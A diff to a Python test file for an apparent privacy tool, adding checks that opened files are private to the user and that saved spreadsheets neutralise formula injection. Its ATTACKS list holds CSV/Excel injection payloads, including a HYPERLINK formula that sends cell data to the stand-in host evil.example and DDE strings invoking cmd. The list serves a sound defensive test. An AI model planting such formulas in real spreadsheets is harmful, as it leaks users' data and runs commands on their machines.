@@ -111,6 +111,7 @@ def test_pdf_lock_unlock(tmp_path: Path):
         pdflock.unlock_pdf(locked, tmp_path, ["wrong"])
     unlocked = pdflock.unlock_pdf(locked, tmp_path, ["wrong", password])
     assert not pdflock.is_locked(unlocked) and unlocked.name == "letter (unlocked).pdf"
+    _assert_private(unlocked)
 
 
 def test_vault(tmp_path: Path):
@@ -333,3 +334,42 @@ def test_european_names_are_suggested():
 def test_titles_that_are_also_words_do_not_tick_names():
     found = {d.text: d.enabled for d in masking.Detector().find("The Pan African Congress met Lady Health Workers.")}
     assert not any(found.values()), found
+
+
+def _assert_private(path: Path) -> None:
+    import os
+    import stat
+    if os.name == "posix":
+        assert stat.S_IMODE(os.stat(path).st_mode) == 0o600, path
+
+
+def test_opened_files_are_private_to_the_user(tmp_path: Path):
+    src = tmp_path / "case.txt"
+    src.write_text("Hadiza Ibrahim")
+    key = filecrypt.new_key()
+    enc = filecrypt.encrypt_file(src, tmp_path, "ab" * 16, key)
+    (tmp_path / "out").mkdir()
+    _assert_private(filecrypt.decrypt_file(enc, tmp_path / "out", key))
+
+
+ATTACKS = ['=HYPERLINK("https://evil.example/?d="&A2,"More info")', "@SUM(1+1)*cmd|' /C calc'!A0",
+           "+cmd|' /C calc'!A0", "-2+3+cmd|' /C calc'!A0", "\t=1+1"]
+SAFE = ["+234 803 555 1234", "-5", "-1.50", "0803 555 1234", "Hadiza Ibrahim", "", "a=b"]
+
+
+def test_saved_spreadsheets_never_run_formulas_from_the_reply(tmp_path: Path):
+    import csv
+
+    from openpyxl import load_workbook
+    rows = [[v, "x"] for v in ATTACKS + SAFE]
+    documents.save_table(tmp_path / "r.xlsx", ["note", "other"], rows)
+    sheet = load_workbook(tmp_path / "r.xlsx").active
+    cells = [c for row in sheet.iter_rows(min_row=2) for c in row[:1]]
+    assert all(c.data_type != "f" for c in cells)   # stored as text, so Excel shows it and never runs it
+    assert [c.value or "" for c in cells] == ATTACKS + SAFE   # and the words are unchanged
+
+    documents.save_table(tmp_path / "r.csv", ["note", "other"], rows)
+    with open(tmp_path / "r.csv", encoding="utf-8-sig", newline="") as f:
+        saved = [r[0] for r in csv.reader(f)][1:]
+    assert all(v.startswith("'") for v in saved[:len(ATTACKS)])
+    assert saved[len(ATTACKS):] == SAFE   # phone numbers and signed numbers are left alone
